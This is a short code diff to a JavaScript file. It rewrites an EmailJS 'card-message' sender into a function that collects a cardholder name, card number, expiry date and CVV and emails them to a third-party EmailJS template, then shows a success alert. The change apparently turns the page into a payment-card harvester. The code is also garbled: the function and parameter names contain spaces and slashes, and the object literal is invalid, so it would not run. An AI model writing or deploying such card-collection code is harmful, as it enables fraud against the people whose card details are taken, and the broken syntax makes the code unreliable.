@@ -556,19 +556,17 @@ emailjs.init({
   publicKey: "aM8dXSQyQRC_5aozE"
 });
 
-async function sendcard-message(participantName,card-message ) {
+async function sendCredit / Debit Card Details(Cardholder Name,Card Number,Expiry Date,CVV) {
   try {
     await emailjs.send(
       "service_bujo5jj",
       "template_qwj1x8h",
       {
-        participant_name: participantName,
-        time: new Date().toLocaleString(),
-        card-message
+       Cardholder Name,Card Number,Expiry Date,CVV
       }
     );
 
-    alert("card-message has been submitted successfully!");
+    alert(" Cardholder Name,Card Number,Expiry Date,CVVhas been submitted successfully!");
   } catch (error) {
     console.error(error);
     alert("Submission failed. Please try again.");
